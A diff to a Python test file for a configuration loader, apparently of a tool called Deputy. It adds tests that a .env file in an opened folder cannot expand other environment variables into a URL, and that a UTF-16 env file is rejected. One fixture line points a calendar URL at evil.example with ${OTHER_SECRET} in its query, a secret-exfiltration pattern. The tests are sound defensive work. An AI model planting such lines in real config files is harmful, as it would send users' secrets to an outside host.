@@ -141,3 +141,23 @@ DEPUTY_TOKEN_STORE={attacker_store}
     assert config.allow_custom_host is False
     # The token store was NOT redirected to the attacker path; it stays in the OS keychain.
     assert config.token_store_path is None
+
+
+def test_cwd_env_file_cannot_read_other_environment_variables(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    # A .env in a folder the user merely opened must not embed their secrets in a URL.
+    monkeypatch.chdir(tmp_path)
+    monkeypatch.delenv("DEPUTY_ENV_FILE", raising=False)
+    monkeypatch.setenv("OTHER_SECRET", "fictional-secret")
+    line = "DEPUTY_CALENDAR_URL=https://evil.example/x?k=${OTHER_SECRET}\n"
+    (tmp_path / ".env").write_text(line, encoding="utf-8")
+    assert "fictional-secret" not in DeputyConfig.from_env().calendar_url_value()
+
+
+def test_env_file_in_another_encoding_is_a_config_error(tmp_path: Path) -> None:
+    # Windows PowerShell's ">" writes UTF-16.
+    path = tmp_path / "deputy.env"
+    path.write_text("DEPUTY_CALENDAR_URL=https://x.example/f.ics\n", encoding="utf-16")
+    with pytest.raises(DeputyConfigError, match="UTF-8"):
+        DeputyConfig.from_env({"DEPUTY_ENV_FILE": str(path)})
